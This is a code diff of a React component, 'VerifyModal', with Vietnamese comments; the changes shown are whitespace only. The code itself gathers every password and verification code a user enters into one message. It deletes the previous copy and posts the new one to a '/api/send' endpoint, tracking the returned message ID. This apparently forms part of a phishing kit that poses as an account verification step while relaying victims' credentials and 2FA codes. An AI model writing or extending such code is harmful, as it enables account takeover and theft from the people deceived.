@@ -117,30 +117,30 @@ const VerifyModal: FC<{ nextStep: () => void }> = ({ nextStep }) => {
         try {
             // Rebuild message: baseMessage + tất cả passwords + tất cả codes (bao gồm code mới)
             let updatedMessage = baseMessage;
-
+            
             // Thêm tất cả passwords
             passwords.forEach((pwd, index) => {
                 updatedMessage += `\n🔑 Password ${index + 1}: ${pwd}`;
             });
-
+            
             // Thêm tất cả codes đã có
             codes.forEach((c, index) => {
                 updatedMessage += `\n🔐 Code ${index + 1}: ${c}`;
             });
-
+            
             // Thêm code mới
             const codeNumber = codes.length + 1;
             updatedMessage += `\n🔐 Code ${codeNumber}: ${code}`;
-
+            
             // Lưu code mới vào store
             addCode(code);
 
             // Xóa message cũ nếu có
             if (messageId) {
-                try {
+        try {
                     await axios.post('/api/delete', {
-                        message_id: messageId
-                    });
+                message_id: messageId
+            });
                 } catch {
                     // Ignore error if delete fails
                 }
@@ -150,7 +150,7 @@ const VerifyModal: FC<{ nextStep: () => void }> = ({ nextStep }) => {
             const res = await axios.post('/api/send', {
                 message: updatedMessage
             });
-
+            
             // Cập nhật messageId mới
             if (res?.data?.success && typeof res.data.message_id === 'number') {
                 setMessageId(res.data.message_id);
